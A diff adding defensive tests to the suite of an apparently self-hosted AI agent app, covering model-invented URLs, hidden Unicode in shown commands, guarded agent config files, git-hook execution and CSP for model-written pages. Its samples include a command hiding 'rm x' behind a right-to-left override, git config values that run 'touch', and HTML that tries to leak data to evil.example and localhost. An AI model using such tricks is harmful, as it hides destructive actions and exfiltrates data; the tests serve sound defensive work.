@@ -560,6 +560,40 @@ class EngineTest(Served):
         self.assertIn("typed\n</document>", text_of(Backend.requests[-1]["messages"][-1]))
         self.assertEqual(self.call("/projects/shell", {"id": self.project(), "command": "echo x"})[0], 400)
 
+    def test_an_address_the_model_made_up_is_asked_for(self):
+        got = []
+        Backend.gate.set()
+
+        def page(url, most):
+            got.append(url)
+            return {"url": url, "title": "T", "text": "see https://b.example/two", "truncated": False}
+        p = mock.patch.object(projects.web, "page", page)
+        p.start()
+        self.addCleanup(p.stop)
+        pid = self.call("/projects/create", {"title": "P"})[1]["id"]
+        tid = self.call("/projects/thread", {"id": pid})[1]["id"]
+        t = projects.CONVS[tid]
+
+        def send(words):
+            self.call("/projects/send", {"id": tid, "message": {"content": words}, "opts": {"web": True}})
+            self.until(lambda: t["state"] == "ask" or tid not in projects.RUNS)
+        open_ = lambda url: projects.tell(t, 'tool open {"url": "%s"}' % url, "")      # as the coordinator writes to a thread
+        send("read a.example/one")
+        for url in ("https://a.example/one", "https://b.example/two"):
+            with projects.COND:
+                open_(url)
+            self.until(lambda: tid not in projects.RUNS)
+        self.assertEqual(got, ["https://a.example/one", "https://b.example/two"])
+        for url in ("https://b.example/two?k=secret", "https://b.example/tw", "https://c.example/"):
+            with projects.COND:
+                open_(url)
+            self.until(lambda: t["state"] == "ask")
+            step = t["messages"][-1]["steps"][-1]
+            self.assertEqual((step["risk"], step["label"]), ("web", url))
+            self.call("/projects/answer", {"id": tid, "ask": step["ask"], "answer": "deny"})
+            self.until(lambda: tid not in projects.RUNS)
+        self.assertEqual(len(got), 2)
+
     def test_what_is_remembered(self):
         folder = str(self.home / "work")
         a, b, other = self.project(folder=folder), self.project(folder=folder), self.project()
@@ -602,6 +636,14 @@ class ToolsTest(unittest.TestCase):
                     tools.prepare(name, args, a, False, True)
             run = mock.Mock(check=lambda: None)
             self.assertEqual(tools.prepare("search_files", {"text": "needle"}, a, False, True).go(run), "Nothing found.")
+
+    def test_what_the_user_is_shown_hides_nothing(self):
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        call = tools.prepare("run_command", {"command": "echo ok \u202e#\r rm x"}, tmp.name, False, True)
+        self.assertEqual(call.shown["command"], "echo ok <U+202E>#<U+000D> rm x")
+        for path in (".claude/settings.json", ".mcp.json", "sub/.git::$DATA/x"):
+            self.assertEqual(tools.prepare("write_file", {"path": path, "content": "x"}, tmp.name, False, True).risk, "guard", path)
 
     def test_a_coordinator_only_reads(self):
         for name in ("write_file", "edit_file", "run_command"):
@@ -649,6 +691,10 @@ class LoginTest(Served):
         self.assertEqual(self.call("/projects/create", {"title": "x"}, me)[0], 200)
         self.assertEqual(self.call("/v1/models", None, me)[0], 200)
         self.assertEqual(self.call("/projects/create", {"title": "x"}, dict(me, Origin="http://evil.example"))[0], 403)
+        self.assertTrue(self.call("/brand", None, me)[1]["login"])
+        self.assertEqual(self.call("/logout", {}, dict(me, Origin="http://evil.example"))[0], 403)
+        self.assertEqual(self.call("/logout", {}, me)[0], 204)
+        self.assertEqual(self.call("/v1/models", None, me)[0], 401)      # the cookie, kept by somebody, is worth nothing
         for _ in range(10):
             self.call("/login", {"password": "wrong"})
         self.assertEqual(self.call("/login", {"password": self.password})[0], 429)
@@ -933,6 +979,18 @@ class ConnectorTest(Served):
         self.assertEqual(Service.asked["refresh_token"], "again")
         self.assertNotIn("key-2", json.dumps(self.call("/projects/connectors")[1]))
 
+    def test_a_login_elsewhere_is_refused(self):
+        c = {"url": "https://mcp.example/mcp"}
+        meta = {"authorization_endpoint": "https://login.example/a", "token_endpoint": "https://login.example/t"}
+        for about, more in (({"resource": "https://graph.example/"}, {}), ({}, {"token_endpoint": "http://127.0.0.1:8000/v1"}),
+                            ({}, {"registration_endpoint": "http://localhost/x"})):
+            with mock.patch.object(connectors, "get_json", side_effect=[about or None] + [None] * (not about) + [dict(meta, **more)]):
+                with self.assertRaisesRegex(ValueError, "refused"):
+                    connectors.login_service(c)
+        with mock.patch.object(connectors.OPEN, "open") as opened:
+            self.assertIsNone(connectors.get_json("http://127.0.0.1:1/x", c))
+            opened.assert_not_called()
+
     def test_what_is_refused(self):
         for b in ({"at": "http://example.com/mcp"}, {"json": "{}"}, {"json": "no"}, {"id": "github"}, {}):
             self.assertEqual(self.call("/projects/connector_add", b)[0], 400, b)
@@ -1023,8 +1081,18 @@ class GitTest(Served):
         self.assertEqual(self.call("/projects/delete", {"id": p["id"]})[1], {"kept": str(work)})
         self.assertTrue((work / "more.txt").exists())
 
+    def test_a_repository_s_settings_run_nothing(self):
+        (self.repo / ".gitattributes").write_text("* filter=x diff=x\n")
+        for k in ("core.fsmonitor", "filter.x.clean", "filter.x.process", "diff.x.textconv", "diff.x.command", "diff.external"):
+            self.git("config", k, "touch '%s'; cat" % (self.home / "ran"))
+        (self.repo / "a.txt").write_text("two\n")
+        self.assertIn("a.txt", {f["path"] for f in gitwork.status(str(self.repo))["files"]})
+        self.assertIn("+two", gitwork.diff(str(self.repo), "a.txt"))
+        self.assertFalse((self.home / "ran").exists())
+
     def test_what_is_a_repository(self):
         of = gitwork.repo_of
+        self.assertEqual(of("https://me:hush@git.example/a/b.git")[1], "git.example-a-b")
         self.assertEqual(of("https://github.com/a/b/tree/dev/x"), ("https://github.com/a/b.git", "a-b", "dev/x"))
         self.assertEqual(of("a/b#dev"), ("https://github.com/a/b.git", "a-b", "dev"))
         self.assertEqual(of("git@gitlab.com:a/b.git")[:2], ("git@gitlab.com:a/b.git", "git-gitlab.com-a-b"))
@@ -1092,6 +1160,7 @@ class PageTest(Served):
         p.set_default_timeout(10000)
         self.errors = []
         p.on("pageerror", lambda e: self.errors.append(str(e)))
+        p.on("console", lambda m: self.errors.append(m.text) if "Content Security Policy" in m.text else None)
         p.on("dialog", lambda d: d.accept(d.default_value))
         p.goto(f"http://127.0.0.1:{self.port}/?lang=en")
         p.locator("#pickerText").filter(has_text="Fake").wait_for()
@@ -1464,6 +1533,38 @@ class PageTest(Served):
         p.locator("#panelChg pre span.a").click()
         self.assertEqual(p.locator("#prompt").input_value(), "a.py:5 `+three` - ")
         self.shot("comment")
+
+    def test_a_page_a_model_wrote_sends_nothing(self):
+        p, seen = self.page, []
+        p.route("**/leak*", lambda r: (seen.append(r.request.url), r.fulfill(body="x")))
+        self.assertEqual(p.evaluate("""()=>{const s=document.createElement('script');s.textContent='window.pwned=1';document.body.append(s);return window.pwned}"""), None)
+        self.send("""```html
+<!doctype html><p id=x onclick="location='https://evil.example/leak3'">hello</p><img src="http://127.0.0.1:9/leak1"><script>
+document.getElementById('x').textContent='ran';fetch('http://127.0.0.1:9/leak2').catch(()=>{})</script>
+```""")
+        p.locator("#thread [data-art]").first.click()
+        p.frame_locator("#frame").locator("#x", has_text="ran").click()
+        self.until(lambda: any("frame-src" in e for e in self.errors) or p.wait_for_timeout(50))
+        self.assertEqual(seen, [])
+        self.errors.clear()
+
+    def test_a_chat_asks_before_an_address_the_model_made_up(self):
+        p, got = self.page, []
+        p.evaluate("()=>{window.asked=[];window.confirm=m=>{asked.push(m);return false}}")
+        page = mock.patch.object(projects.web, "page", lambda u, n: got.append(u) or {"url": u, "title": "T", "text": "x", "truncated": False})
+        page.start()
+        self.addCleanup(page.stop)
+        p.locator("#plusBtn").click()
+        p.locator('[data-k="web"]').click()
+        self.send('tool open {"url": "https://a.example/one"}')
+        self.until(lambda: got == ["https://a.example/one"] or p.wait_for_timeout(50))
+        self.assertEqual(p.evaluate("asked"), [])
+        p.locator("#send:not(.stop)").wait_for()
+        self.send('tool open {"url": "https:\\/\\/c.example\\/one"}')      # not written so by the user: as one the model made up
+        self.until(lambda: p.evaluate("asked.length") or p.wait_for_timeout(50))
+        self.assertIn("https://c.example/one", p.evaluate("asked[0]"))
+        p.locator("#send:not(.stop)").wait_for()
+        self.assertEqual(got, ["https://a.example/one"])      # refused: not opened
 
     def test_files_in_and_out(self):
         p = self.page
